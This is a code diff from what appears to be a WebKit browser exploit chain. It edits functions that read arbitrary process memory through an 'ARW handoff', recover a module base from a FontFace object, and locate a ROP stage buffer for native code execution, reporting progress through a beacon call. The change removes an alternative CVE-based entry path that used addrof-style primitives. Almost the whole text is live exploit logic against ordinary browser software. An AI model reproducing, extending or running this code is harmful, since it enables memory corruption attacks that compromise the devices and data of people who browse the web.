@@ -57,18 +57,6 @@ const STAGE_FONT_B64 =
 
 //#region view
 function read_memory(address, length, label) {
-  if (globalThis.USE_CVE_ENTRY) {
-    const a = to_number(address);
-    const n = to_number(length);
-    if (a <= 0) throw new RangeError('invalid read address');
-    if (n <= 0 || n > 0x10000) throw new RangeError('invalid read length: ' + length);
-    const bytes = new Array(n);
-    for (let i = 0; i < n; ) {
-      const q = cve_read64(BigInt(a + i));
-      for (let b = 0; b < 8 && i < n; b++, i++) bytes[i] = Number((q >> BigInt(8 * b)) & 0xffn);
-    }
-    return bytes;
-  }
   if (!arw_handoff) throw new Error('ARW handoff is not ready');
 
   const addr = to_number(address);
@@ -291,10 +279,6 @@ function read_client_module() {
   const read_backing = read_qword(client_bytes, 16);
   const read_promise = read_qword(client_bytes, 24);
   const module = client_address_point - impl.wk_client_ap;
-  if (globalThis.USE_CVE_ENTRY) {
-    if (!is_module_base(module)) throw new Error('FONTFACE_CLIENT_SHAPE');
-    return module;
-  }
   if (!is_module_base(module) || read_backing !== arw_handoff.backing || read_promise !== arw_handoff.loaded_promise)
     throw new Error('FONTFACE_CLIENT_SHAPE');
   return module;
@@ -433,21 +417,11 @@ async function boot_native_stage(handoff) {
     stage_set.add(target);
     target_added = stage_set.has(target) === true;
     if (!target_added) throw new Error('STAGE_TARGET_ADD');
-    let consumer_table, consumer_op, consumer_max, stage;
-    if (globalThis.USE_CVE_ENTRY) {
-      // Clean carrier: no live WebKit consumer table to walk; the ROP stage
-      // buffer's native address comes straight from addrof.
-      consumer_table = 0;
-      consumer_op = 1;
-      consumer_max = 512;
-      stage = { set_object: 0, face: 0, backing: Number(cve_ab_backing(stage_raw)) };
-    } else {
-      consumer_table = read_qword(winner_view, TABLE_OFFSET);
-      consumer_op = read_uint32(winner_view, OP_COUNT_OFFSET);
-      consumer_max = read_uint32(winner_view, MAX_OP_OFFSET);
-      if (!is_heap_pointer(consumer_table) || consumer_op !== 1 || consumer_max !== 512) throw new Error('STAGE_CONSUMER_META');
-      stage = locate_stage(module, consumer_table, arw_handoff.backing);
-    }
+    const consumer_table = read_qword(winner_view, TABLE_OFFSET);
+    const consumer_op = read_uint32(winner_view, OP_COUNT_OFFSET);
+    const consumer_max = read_uint32(winner_view, MAX_OP_OFFSET);
+    if (!is_heap_pointer(consumer_table) || consumer_op !== 1 || consumer_max !== 512) throw new Error('STAGE_CONSUMER_META');
+    const stage = locate_stage(module, consumer_table, arw_handoff.backing);
     beacon(
       'STAGE_LOCATED',
       `table=0x${hex64(consumer_table)}|op=${consumer_op}|max=${consumer_max}|set=0x${hex64(stage.set_object)}|face=0x${hex64(stage.face)}|backing=0x${hex64(stage.backing)}|signature=1`,
